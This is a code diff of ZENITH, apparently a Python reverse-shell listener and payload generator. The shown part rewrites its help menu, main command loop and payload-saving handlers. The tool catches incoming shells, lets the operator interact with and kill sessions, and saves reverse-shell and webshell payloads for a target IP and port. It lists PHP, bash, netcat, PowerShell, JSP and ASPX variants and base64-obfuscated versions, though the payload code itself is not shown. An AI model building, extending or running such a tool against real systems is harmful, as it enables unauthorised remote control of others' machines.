-║  {self.colors.YELLOW}📖 ZENITH COMMANDS{self.colors.CYAN}                                             ║
-╠═══════════════════════════════════════════════════════════════╣
-║  {self.colors.WHITE}help{self.colors.RESET}            - Show this help
-║  {self.colors.WHITE}payloads{self.colors.RESET}         - Show all working payloads
-║  {self.colors.WHITE}save <lang> <ip> <port> [ext]{self.colors.RESET} - Save payload
-║  {self.colors.WHITE}saveall <ip> <port>{self.colors.RESET}  - Save ALL PHP variants
-║  {self.colors.WHITE}sessions{self.colors.RESET}         - List active sessions
-║  {self.colors.WHITE}interact <id>{self.colors.RESET}    - Interact with session
-║  {self.colors.WHITE}kill <id>{self.colors.RESET}        - Kill session
-║  {self.colors.WHITE}killport{self.colors.RESET}         - Kill process using port
-║  {self.colors.WHITE}clear{self.colors.RESET}            - Clear screen
-║  {self.colors.WHITE}exit{self.colors.RESET}             - Exit ZENITH
-╠═══════════════════════════════════════════════════════════════╣
-║  {self.colors.YELLOW}📝 EXAMPLES:{self.colors.RESET}
-║  {self.colors.DIM}• save php_system 192.168.140.82 4444 phtml{self.colors.RESET}
-║  {self.colors.DIM}• save php_system 192.168.140.82 4444 php5{self.colors.RESET}
-║  {self.colors.DIM}• save python 192.168.140.82 4444{self.colors.RESET}
-║  {self.colors.DIM}• save bash 192.168.140.82 4444{self.colors.RESET}
-║  {self.colors.DIM}• saveall 192.168.140.82 4444{self.colors.RESET}
-╠═══════════════════════════════════════════════════════════════╣
-║  {self.colors.YELLOW}📁 SUPPORTED LANGUAGES:{self.colors.RESET}
-║  {self.colors.DIM}php_system, php_exec, php_shell_exec, php_passthru, php_popen{self.colors.RESET}
-║  {self.colors.DIM}php_webshell, python, python_pty, bash, bash_udp, bash_nc{self.colors.RESET}
-║  {self.colors.DIM}bash_socat, nc_linux, nc_windows, powershell, jsp, aspx{self.colors.RESET}
-║  {self.colors.DIM}perl, ruby, nodejs, lua, awk, telnet{self.colors.RESET}
-╚═══════════════════════════════════════════════════════════════╝
+{self.colors.CYAN}╔════════════════════════════════════════════════════════════════════════╗
+║  {self.colors.YELLOW}📖 ZENITH COMMAND REFERENCE{self.colors.CYAN}                                          ║
+╠════════════════════════════════════════════════════════════════════════╣
+║  {self.colors.WHITE}Core Commands:{self.colors.RESET}
+║  {self.colors.GREEN}help{self.colors.RESET}              Show this help message
+║  {self.colors.GREEN}payloads{self.colors.RESET}           Show all working payloads
+║  {self.colors.GREEN}save <lang> <ip> <port> [ext]{self.colors.RESET} - Save a payload
+║  {self.colors.GREEN}saveall <ip> <port>{self.colors.RESET}  Save ALL PHP variants
+║  {self.colors.GREEN}sessions{self.colors.RESET}           List all active sessions
+║  {self.colors.GREEN}interact <id>{self.colors.RESET}      Connect to a session
+║  {self.colors.GREEN}kill <id>{self.colors.RESET}          Terminate a session
+║  {self.colors.GREEN}killport{self.colors.RESET}           Kill port processes
+║  {self.colors.GREEN}clear{self.colors.RESET}              Clear screen
+║  {self.colors.GREEN}exit{self.colors.RESET}               Exit ZENITH
+╠════════════════════════════════════════════════════════════════════════╣
+║  {self.colors.YELLOW}📝 USAGE EXAMPLES:{self.colors.RESET}
+║  {self.colors.DIM}save php_system 192.168.1.100 4444{self.colors.RESET}
+║  {self.colors.DIM}save php_system 192.168.1.100 4444 phtml{self.colors.RESET}
+║  {self.colors.DIM}save python 192.168.1.100 4444{self.colors.RESET}
+║  {self.colors.DIM}save bash 192.168.1.100 4444{self.colors.RESET}
+║  {self.colors.DIM}saveall 192.168.1.100 4444{self.colors.RESET}
+║  {self.colors.DIM}interact abc12345{self.colors.RESET}
+║  {self.colors.DIM}kill abc12345{self.colors.RESET}
+╠════════════════════════════════════════════════════════════════════════╣
+║  {self.colors.YELLOW}🔧 SUPPORTED LANGUAGES ({len([m for m in dir(self.payload) if not m.startswith('_')])} methods):{self.colors.RESET}
+║  {self.colors.DIM}PHP: php_system, php_exec, php_shell_exec, php_passthru, php_popen{self.colors.RESET}
+║  {self.colors.DIM}     php_proc_open, php_webshell, php_webshell_post{self.colors.RESET}
+║  {self.colors.DIM}Python: python, python_pty, python_windows{self.colors.RESET}
+║  {self.colors.DIM}Bash: bash, bash_udp, bash_nc, bash_socat{self.colors.RESET}
+║  {self.colors.DIM}Netcat: nc_linux, nc_windows{self.colors.RESET}
+║  {self.colors.DIM}Web: powershell, jsp, aspx{self.colors.RESET}
+║  {self.colors.DIM}Scripts: perl, ruby, nodejs, lua, awk{self.colors.RESET}
+║  {self.colors.DIM}Obfuscated: base64_bash, base64_python, base64_nc{self.colors.RESET}
+╚════════════════════════════════════════════════════════════════════════╝
         """)
     
     # ============================================================
-    # RUN
+    # MAIN EVENT LOOP
     # ============================================================
     
     def run(self):
+        """Main ZENITH event loop"""
         print(BANNER)
-        self.log("Zenith started")
+        self.log("ZENITH started - Professional Edition v" + VERSION)
         
-        port_input = input(f"{self.colors.CYAN}[?] Port [default: 4444]: {self.colors.RESET}").strip()
-        self.port = int(port_input) if port_input else 4444
+        # Get port
+        port_input = input(f"{self.colors.CYAN}[?] Listening port [default 4444]: {self.colors.RESET}").strip()
+        self.port = int(port_input) if port_input.isdigit() else 4444
         
-        listener_thread = threading.Thread(target=self.start_listener, args=(self.port,))
-        listener_thread.daemon = True
+        # Start listener in background thread
+        listener_thread = threading.Thread(target=self.start_listener, args=(self.port,), daemon=True)
         listener_thread.start()
         
         time.sleep(0.5)
         self.show_help()
         
+        # Main command loop
         while self.running:
             try:
                 cmd = input(f"\n{self.colors.CYAN}zenith> {self.colors.RESET}").strip().lower()
@@ -696,6 +850,7 @@ class Zenith:
                     continue
                 
                 if cmd in ['exit', 'quit', 'q']:
+                    self.print_status("Shutting down...", "WARNING")
                     self.running = False
                     break
                 
@@ -708,33 +863,10 @@ class Zenith:
                     self.show_payloads(ip)
                 
                 elif cmd.startswith('save '):
-                    parts = cmd.split()
-                    if len(parts) >= 4:
-                        lang = parts[1]
-                        ip = parts[2]
-                        try:
-                            port = int(parts[3])
-                        except ValueError:
-                            print(f"{self.colors.RED}[-] Invalid port{self.colors.RESET}")
-                            continue
-                        ext = parts[4] if len(parts) >= 5 else ''
-                        self.save_payload(lang, ip, port, ext)
-                    else:
-                        print(f"{self.colors.YELLOW}[!] Usage: save <language> <ip> <port> [extension]{self.colors.RESET}")
-                        print(f"{self.colors.DIM}  Example: save php_system 192.168.140.82 4444 phtml{self.colors.RESET}")
+                    self._handle_save_command(cmd)
                 
                 elif cmd.startswith('saveall '):
-                    parts = cmd.split()
-                    if len(parts) >= 3:
-                        ip = parts[1]
-                        try:
-                            port = int(parts[2])
-                        except ValueError:
-                            print(f"{self.colors.RED}[-] Invalid port{self.colors.RESET}")
-                            continue
-                        self.save_all_php(ip, port)
-                    else:
-                        print(f"{self.colors.YELLOW}[!] Usage: saveall <ip> <port>{self.colors.RESET}")
+                    self._handle_saveall_command(cmd)
                 
                 elif cmd == 'sessions':
                     self.list_sessions()
@@ -744,14 +876,14 @@ class Zenith:
                     if len(parts) >= 2:
                         self.interact(parts[1])
                     else:
-                        print(f"{self.colors.YELLOW}[!] Usage: interact <session_id>{self.colors.RESET}")
+                        self.print_status("Usage: interact <session_id>", "WARNING")
                 
                 elif cmd.startswith('kill '):
                     parts = cmd.split()
                     if len(parts) >= 2:
                         self.kill_session(parts[1])
                     else:
-                        print(f"{self.colors.YELLOW}[!] Usage: kill <session_id>{self.colors.RESET}")
+                        self.print_status("Usage: kill <session_id>", "WARNING")
                 
                 elif cmd == 'killport':
                     self.kill_port()
@@ -760,35 +892,79 @@ class Zenith:
                     os.system('clear')
                 
                 else:
-                    print(f"{self.colors.YELLOW}[!] Unknown command. Type 'help'{self.colors.RESET}")
+                    self.print_status(f"Unknown command: {cmd}", "WARNING")
+                    self.print_status("Type 'help' for available commands", "INFO")
                     
             except KeyboardInterrupt:
-                print(f"\n{self.colors.YELLOW}[!] Use 'exit' to quit{self.colors.RESET}")
+                self.print_status("Use 'exit' to quit ZENITH", "WARNING")
                 continue
+            except Exception as e:
+                self.print_status(f"Error: {e}", "ERROR")
+                self.log(f"Error in main loop: {e}", "ERROR")
         
-        print(f"\n{self.colors.GREEN}[+] Goodbye!{self.colors.RESET}")
-        self.log("Zenith stopped")
+        # Cleanup
+        self.running = False
+        for session_id in list(self.sessions.keys()):
+            self.kill_session(session_id)
+        
+        print(f"\n{self.colors.GREEN}[+] Goodbye!{self.colors.RESET}\n")
+        self.log("ZENITH stopped")
         self.logger.close()
+    
+    def _handle_save_command(self, cmd):
+        """Handle 'save' command"""
+        parts = cmd.split()
+        if len(parts) >= 4:
+            lang = parts[1]
+            ip = parts[2]
+            try:
+                port = int(parts[3])
+            except ValueError:
+                self.print_status("Invalid port number", "ERROR")
+                return
+            ext = parts[4] if len(parts) >= 5 else ''
+            self.save_payload(lang, ip, port, ext)
+        else:
+            self.print_status("Usage: save <language> <ip> <port> [extension]", "WARNING")
+            self.print_status("Example: save php_system 192.168.1.100 4444 phtml", "INFO")
+    
+    def _handle_saveall_command(self, cmd):
+        """Handle 'saveall' command"""
+        parts = cmd.split()
+        if len(parts) >= 3:
+            ip = parts[1]
+            try:
+                port = int(parts[2])
+            except ValueError:
+                self.print_status("Invalid port number", "ERROR")
+                return
+            self.save_all_php(ip, port)
+        else:
+            self.print_status("Usage: saveall <ip> <port>", "WARNING")
+            self.print_status("Example: saveall 192.168.1.100 4444", "INFO")
 
 # ============================================================
-# ENTRY POINT
+# ENTRY POINT & SIGNAL HANDLING
 # ============================================================
+
+def signal_handler(sig, frame):
+    """Handle Ctrl+C gracefully"""
+    print(f"\n{Colors.YELLOW}[!] Received interrupt signal...{Colors.RESET}")
+    sys.exit(0)
 
 def main():
-    def signal_handler(sig, frame):
-        print(f"\n{Colors.YELLOW}[!] Exiting...{Colors.RESET}")
-        sys.exit(0)
-    
+    """Main entry point"""
     signal.signal(signal.SIGINT, signal_handler)
     
     try:
         zenith = Zenith()
         zenith.run()
     except KeyboardInterrupt:
-        print(f"\n{Colors.YELLOW}[!] Goodbye!{Colors.RESET}")
+        print(f"\n{Colors.YELLOW}[!] Interrupted by user{Colors.RESET}")
         sys.exit(0)
     except Exception as e:
-        print(f"{Colors.RED}[-] Error: {e}{Colors.RESET}")
+        print(f"{Colors.RED}[-] Critical error: {e}{Colors.RESET}")
+        traceback.print_exc()
         sys.exit(1)
 
 if __name__ == "__main__":
